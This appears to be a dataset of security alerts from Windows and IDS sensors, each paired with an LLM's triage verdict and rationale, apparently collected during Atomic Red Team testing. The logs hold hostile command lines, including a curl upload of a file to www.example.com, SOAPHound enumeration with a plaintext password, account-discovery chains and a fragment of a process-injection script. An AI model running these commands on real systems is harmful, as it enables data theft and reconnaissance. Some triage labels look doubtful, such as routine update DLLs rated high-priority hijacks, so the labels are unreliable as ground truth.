+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query is part of normal network operations or a known benign activity.', 'Check for additional alerts with the same ID to determine if there is a pattern.', 'Review the DNS query context in the network traffic to confirm if it aligns with legitimate behavior.']"
+ait:santos:1687201801.11040370,"rule.level: 10
+rule.description: Multiple IDS alerts for same id.
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-182bf16d
+data.dstip: ip-dee87d76
+data.id: 1:2027863:4
+full_log: 01/14/2022-07:20:14.495597  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-182bf16d:13542 -> ip-priv-27407c54:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id.' indicates a benign DNS query to a TLD, which is likely a false positive. The classification as 'Potentially Bad Traffic' does not confirm malicious intent, and the query appears to be routine.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query is part of normal network operations or a known benign activity.', 'Check for additional alerts with the same ID to determine if there is a pattern.', 'Review the DNS query context in the network traffic to confirm if it aligns with legitimate behavior.']"
+ait:santos:1687211238.18522418,"rule.level: 10
+rule.description: Multiple IDS alerts for same id.
+rule.groups: ids
+agent.name: host-f426adde
+decoder.name: snort
+location: /var/log/suricata/fast.log
+data.srcip: ip-priv-912288bd
+data.dstip: ip-a3d6c4d4
+data.id: 1:2027863:4
+full_log: 01/14/2022-09:57:31.709770  [**] [1:2027863:4] ET INFO Observed DNS Query to .biz TLD [**] [Classification: Potentially Bad Traffic] [Priority: 2] {UDP} ip-priv-912288bd:42672 -> ip-priv-00dec58d:53
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: The alert 'Multiple IDS alerts for same id.' indicates a benign DNS query to a TLD, which is likely a false positive. The classification as 'Potentially Bad Traffic' does not confirm malicious intent, and the query appears to be routine.
+EVIDENCE: ['rule.description', 'rule.groups', 'data.srcip', 'data.dstip', 'data.id', 'full_log']
+NEXT STEPS: ['Verify if the DNS query is part of normal network operations or a known benign activity.', 'Check for additional alerts with the same ID to determine if this is part of a larger pattern.', 'Review the DNS query context in the network traffic to confirm if it aligns with legitimate behavior.']"
+rieger:7Rce15cB1Hp-jZ7fya1f,"rule.level: 4
+rule.description: Powershell process spawned powershell instance
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Execution
+rule.mitre.technique: PowerShell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+data.win.eventdata.parentImage: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+data.win.eventdata.commandLine: \""powershell.exe\"" &amp; {C:\\AtomicRedTeam\\atomics\\T1059.001\\bin\\SOAPHound.exe --user $env:USERNAME --password P@ssword1 --domain $env:USERDOMAIN --dc ip-priv-3c30d220 --bhdump --cachefilename c:\\temp\\cache.txt --outputdirectory c:\\temp\\test2}
+data.win.eventdata.parentCommandLine: \""C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\""
+data.win.eventdata.user: user-771777d9
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1086,technique_name=PowerShell
+UtcTime: 2025-07-04 20:26:45.317
+ProcessGuid: {ff3427f9-3905-6868-2503-000000001400}
+ProcessId: 6692
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+FileVersion: 10.0.26100.3323 (WinBuild.160101.0800)
+Des
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The PowerShell process spawned a new instance with a command line that includes SOAPHound.exe, which is associated with credential dumping. This is a clear sign of malicious activity.
+EVIDENCE: ['data.win.eventdata.commandLine', 'rule.mitre.technique', 'rule.mitre.tactic']
+NEXT STEPS: ['Investigate the origin of the PowerShell process and verify if it was initiated by a legitimate user or an attacker.', 'Check the system for signs of credential dumping or lateral movement using the credentials obtained.', 'Review the command line arguments for any suspicious or obfuscated commands.']"
+rieger:QBcu15cB1Hp-jZ7fM6_g,"rule.level: 4
+rule.description: Windows command prompt started by an abnormal process
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Execution
+rule.mitre.technique: Windows Command Shell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\cmd.exe
+data.win.eventdata.parentImage: C:\\Windows\\PSEXESVC.exe
+data.win.eventdata.commandLine: \""cmd\""
+data.win.eventdata.parentCommandLine: C:\\WINDOWS\\PSEXESVC.exe
+data.win.eventdata.user: user-411be685
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1059,technique_name=Command-Line Interface
+UtcTime: 2025-07-04 20:41:01.554
+ProcessGuid: {ff3427f9-3c5d-6868-f003-000000001400}
+ProcessId: 9892
+Image: C:\Windows\System32\cmd.exe
+FileVersion: 10.0.26100.4202 (WinBuild.160101.0800)
+Description: Windows 
+
+--- LLM ---
+TP? True | priority high | conf 0.85
+RATIONALE: A command prompt was started by an abnormal process (PSEXESVC.exe), which is often used for malicious purposes. This indicates potential execution of malicious commands.
+EVIDENCE: ['data.win.eventdata.image', 'data.win.eventdata.parentImage', 'data.win.eventdata.commandLine', 'data.win.eventdata.parentCommandLine']
+NEXT STEPS: ['Investigate the parent process (PSEXESVC.exe) for any suspicious behavior or persistence mechanisms.', 'Check the command line arguments of the cmd.exe process for any malicious or unusual commands.', 'Review the user account (user-411be685) for any signs of privilege escalation or unauthorized access.']"
+rieger:8hdp15cB1Hp-jZ7fQbJO,"rule.level: 3
+rule.description: Suspicious Windows cmd shell execution
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Discovery, Execution
+rule.mitre.technique: Account Discovery, Windows Command Shell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\curl.exe
+data.win.eventdata.parentImage: C:\\Windows\\System32\\cmd.exe
+data.win.eventdata.commandLine: C:\\Windows\\System32\\Curl.exe  -T c:\\temp\\atomictestfile.txt www.example.com
+data.win.eventdata.parentCommandLine: \""cmd.exe\"" /c C:\\Windows\\System32\\Curl.exe -T c:\\temp\\atomictestfile.txt www.example.com &amp; C:\\Windows\\System32\\Curl.exe --upload-file c:\\temp\\atomictestfile.txt www.example.com &amp; C:\\Windows\\System32\\Curl.exe -d c:\\temp\\atomictestfile.txt www.example.com &amp; C:\\Windows\\Sys
+data.win.eventdata.user: user-771777d9
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1059,technique_name=Command-Line Interface
+UtcTime: 2025-07-04 21:47:38.353
+ProcessGuid: {ff3427f9-4bfa-6868-1006-000000001400}
+ProcessId: 5752
+Image: C:\Windows\System32\curl.exe
+FileVersion: 8.13.0
+Description: The curl executable
+Product: The curl 
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The alert indicates suspicious command-line execution with curl, which is often used for data exfiltration or command and control. The command line includes multiple curl commands with file transfer options, suggesting potential malicious activity.
+EVIDENCE: ['data.win.eventdata.commandLine', 'data.win.eventdata.parentCommandLine', 'data.win.eventdata.image', 'data.win.eventdata.parentImage']
+NEXT STEPS: ['Investigate the origin of the curl.exe execution and verify if it is a legitimate system process.', 'Check for additional suspicious network activity or file transfers associated with the curl.exe process.', ""Review the user account 'user-771777d9' for any signs of privilege escalation or unauthorized access.""]"
+rieger:eEdTz5cBxOat6TbbbV1X,"rule.level: 5
+rule.description: SessionEnv was unavailable to handle a notification event.
+rule.groups: windows, windows_application
+agent.name: host-468df698
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 6000
+data.win.system.message: ""The winlogon notification subscriber <SessionEnv> was unavailable to handle a notification event.""
+
+--- LLM ---
+TP? False | priority low | conf 0.9500000000000001
+RATIONALE: This alert indicates a system-level event related to session environment handling, which is typically benign and does not reflect malicious activity.
+EVIDENCE: ['rule.description', 'data.win.system.eventID', 'data.win.system.message']
+NEXT STEPS: ['Verify if the SessionEnv service is running or if there are related errors in the event logs.', 'Check for other related system events that may indicate a deeper issue with the system or application environment.']"
+rieger:uqmu2pcBGfDWR0X_074N,"rule.level: 3
+rule.description: Suspicious Windows cmd shell execution
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Discovery, Execution
+rule.mitre.technique: Account Discovery, Windows Command Shell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\quser.exe
+data.win.eventdata.parentImage: C:\\Windows\\System32\\cmd.exe
+data.win.eventdata.commandLine: quser  /SERVER:\""localhost\""
+data.win.eventdata.parentCommandLine: \""cmd.exe\"" /c cmd.exe /C whoami &amp; wmic useraccount get /ALL &amp; quser /SERVER:\""localhost\"" &amp; quser &amp; qwinsta.exe /server:localhost &amp; qwinsta.exe &amp; for /F \""tokens=1,2\"" %i in ('qwinsta /server:localhost ^| findstr \""Active Disc\""') do @echo %i | find /v \""#\"" | find /v \""cons
+data.win.eventdata.user: user-771777d9
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1033,technique_name=System Owner/User Discovery
+UtcTime: 2025-07-05 13:02:57.390
+ProcessGuid: {ff3427f9-2281-6869-9401-000000001500}
+ProcessId: 2460
+Image: C:\Windows\System32\quser.exe
+FileVersion: 10.0.26100.1882 (WinBuild.160101.0800)
+Description: Q
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The command line includes multiple account discovery commands like 'wmic useraccount get /ALL', 'quser', and 'qwinsta.exe', which are commonly used for reconnaissance. This indicates an attacker is gathering information about the system and users.
+EVIDENCE: ['data.win.eventdata.commandLine', 'data.win.eventdata.parentCommandLine', 'rule.mitre.technique']
+NEXT STEPS: ['Investigate the parent process (cmd.exe) for any suspicious activity or command injection.', 'Check for other similar command executions or account discovery attempts in the system logs.', ""Verify if the user 'user-771777d9' has legitimate access to perform these commands.""]"
+rieger:ZAr035cBiGYaRV9XO7Ig,"rule.level: 6
+rule.description: Possible DLL search order hijack by C:\\Windows\\SystemTemp\\{5BC2AA27-E918-46DE-A629-AB71C1D40E4D}\\ssshim.dll created in Windows root folder
+rule.groups: sysmon, sysmon_eid11_detections, windows
+rule.mitre.tactic: Persistence, Privilege Escalation, Defense Evasion
+rule.mitre.technique: DLL Search Order Hijacking, DLL Side-Loading
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 11
+data.win.eventdata.image: C:\\WINDOWS\\System32\\svchost.exe
+data.win.eventdata.targetFilename: C:\\Windows\\SystemTemp\\{5BC2AA27-E918-46DE-A629-AB71C1D40E4D}\\ssshim.dll
+data.win.eventdata.user: user-411be685
+data.win.system.message: ""File created:
+RuleName: technique_id=T1047,technique_name=File System Permissions Weakness
+UtcTime: 2025-07-06 13:36:48.089
+ProcessGuid: {ff3427f9-51d7-686a-1400-000000001600}
+ProcessId: 1184
+Image: C:\WINDOWS\System32\svchost.exe
+TargetFilename: C:\Windows\SystemTemp\{5BC2AA27-E918-46DE-A629
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The alert indicates a DLL search order hijack with a suspicious DLL created in the Windows root folder, which is a common technique used by attackers for persistence and code execution.
+EVIDENCE: ['data.win.eventdata.targetFilename', 'data.win.eventdata.image', 'rule.description', 'rule.mitre.technique']
+NEXT STEPS: ['Investigate the origin of the svchost.exe process and verify if it is legitimate.', 'Check the SystemTemp directory for any other suspicious files or folders.', 'Review the registry for any modifications to the DLL search path.']"
+rieger:rKmt2pcBGfDWR0X_br7n,"rule.level: 3
+rule.description: Suspicious Windows cmd shell execution
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Discovery, Execution
+rule.mitre.technique: Account Discovery, Windows Command Shell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\wscript.exe
+data.win.eventdata.parentImage: C:\\Windows\\System32\\cmd.exe
+data.win.eventdata.commandLine: wscript  \""C:\\AtomicRedTeam\\atomics\\T1059.007\\src\\sys_info.js\""
+data.win.eventdata.parentCommandLine: \""cmd.exe\"" /c wscript \""C:\\AtomicRedTeam\\atomics\\T1059.007\\src\\sys_info.js\""
+data.win.eventdata.user: user-771777d9
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1059,technique_name=Command-Line Interface
+UtcTime: 2025-07-05 13:01:23.197
+ProcessGuid: {ff3427f9-2223-6869-8901-000000001500}
+ProcessId: 4496
+Image: C:\Windows\System32\wscript.exe
+FileVersion: 5.812.10240.16384
+Description: Microsoft ® Windows Based
+
+--- LLM ---
+TP? True | priority medium | conf 0.9500000000000001
+RATIONALE: The alert indicates a suspicious Windows command shell execution using wscript.exe, which is commonly used for command-line interface interactions. The command line references an Atomic Red Team artifact, suggesting potential attacker activity.
+EVIDENCE: ['rule.description', 'data.win.eventdata.image', 'data.win.eventdata.commandLine', 'data.win.eventdata.parentCommandLine']
+NEXT STEPS: ['Investigate the origin of the command-line execution and verify if it was initiated by a legitimate process.', 'Check for additional suspicious processes or command-line executions in the same timeframe.', 'Review the Atomic Red Team artifact referenced to determine if it was used in a simulated attack or a real compromise.']"
+rieger:dQoM4JcBiGYaRV9XRrXE,"rule.level: 10
+rule.description: Powershell script may be using Base64 decoding method
+rule.groups: windows,  powershell
+rule.mitre.tactic: Defense Evasion
+rule.mitre.technique: Deobfuscate/Decode Files or Information
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 4104
+data.win.system.message: ""Creating Scriptblock text (1 of 1):
+Function Main
+	{
+		$Win32Functions = Get-Win32Functions
+		$Win32Types = Get-Win32Types
+		$Win32Constants =  Get-Win32Constants
+		
+		$RemoteProcHandle = [IntPtr]::Zero
+	
+		#If a remote process to inject in to is specified, get a handle to it
+		if (($ProcId -ne $n
+
+--- LLM ---
+TP? True | priority medium | conf 0.85
+RATIONALE: The alert indicates PowerShell script activity involving Base64 decoding, which is commonly used for obfuscation or execution of malicious payloads. The presence of scriptblock text creation suggests potential defense evasion.
+EVIDENCE: ['rule.description', 'rule.mitre.tactic', 'rule.mitre.technique', 'data.win.system.eventID', 'data.win.system.message']
+NEXT STEPS: ['Investigate the PowerShell scriptblock text for obfuscated or malicious code.', 'Check the origin of the script and whether it was initiated by a known or suspicious process.', 'Monitor for additional signs of PowerShell-based attacks or lateral movement.']"
+rieger:tRfX1pcB1Hp-jZ7ffqm0,"rule.level: 4
+rule.description: Windows command prompt started by an abnormal process
+rule.groups: sysmon, sysmon_eid1_detections, windows
+rule.mitre.tactic: Execution
+rule.mitre.technique: Windows Command Shell
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 1
+data.win.eventdata.image: C:\\Windows\\System32\\cmd.exe
+data.win.eventdata.parentImage: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe
+data.win.eventdata.commandLine: \""cmd.exe\"" /c cmd /r cmd&lt;\""C:\\AtomicRedTeam\\atomics\\T1059.003\\src\\t1059.003_cmd.cmd\""
+data.win.eventdata.parentCommandLine: \""C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\""
+data.win.eventdata.user: user-771777d9
+data.win.system.message: ""Process Create:
+RuleName: technique_id=T1059,technique_name=Command-Line Interface
+UtcTime: 2025-07-04 19:08:53.181
+ProcessGuid: {ff3427f9-26c5-6868-0c02-000000001400}
+ProcessId: 5676
+Image: C:\Windows\System32\cmd.exe
+FileVersion: 10.0.26100.4202 (WinBuild.160101.0800)
+Description: Windows 
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The alert indicates a command prompt was started by an abnormal process, with a suspicious command line referencing an Atomic Red Team artifact. This suggests potential exploitation or malicious activity.
+EVIDENCE: ['data.win.eventdata.commandLine', 'data.win.eventdata.parentImage', 'data.win.eventdata.parentCommandLine']
+NEXT STEPS: ['Investigate the parent PowerShell process for any suspicious activity or command execution.', 'Check the referenced command file for malicious content or obfuscation.', 'Review the user account and process execution history for signs of compromise.']"
+rieger:Twrz35cBiGYaRV9XnrLX,"rule.level: 6
+rule.description: Possible DLL search order hijack by C:\\Windows\\SoftwareDistribution\\Download\\d334d481a47cb98edae87007427d1718\\Metadata\\WinREAgent.dll created in Windows root folder
+rule.groups: sysmon, sysmon_eid11_detections, windows
+rule.mitre.tactic: Persistence, Privilege Escalation, Defense Evasion
+rule.mitre.technique: DLL Search Order Hijacking, DLL Side-Loading
+agent.name: host-41a7d054
+decoder.name: windows_eventchannel
+location: EventChannel
+data.win.system.eventID: 11
+data.win.eventdata.image: C:\\WINDOWS\\System32\\svchost.exe
+data.win.eventdata.targetFilename: C:\\Windows\\SoftwareDistribution\\Download\\d334d481a47cb98edae87007427d1718\\Metadata\\WinREAgent.dll
+data.win.eventdata.user: user-411be685
+data.win.system.message: ""File created:
+RuleName: technique_id=T1047,technique_name=File System Permissions Weakness
+UtcTime: 2025-07-06 13:36:11.518
+ProcessGuid: {ff3427f9-51d7-686a-1400-000000001600}
+ProcessId: 1184
+Image: C:\WINDOWS\System32\svchost.exe
+TargetFilename: C:\Windows\SoftwareDistribution\Download\d334d
+
+--- LLM ---
+TP? True | priority high | conf 0.9500000000000001
+RATIONALE: The alert indicates a DLL search order hijack attempt, with a suspicious DLL being created in a non-standard location. This is a known technique used for persistence and defense evasion.
+EVIDENCE: ['data.win.eventdata.image', 'data.win.eventdata.targetFilename', 'rule.description', 'rule.mitre.technique']
+NEXT STEPS: ['Investigate the origin of the svchost.exe process and verify if it is legitimate.', 'Check for other suspicious DLLs or files in the SoftwareDistribution\\Download directory.', 'Review system logs for any other unusual service creation or file modification events.']"
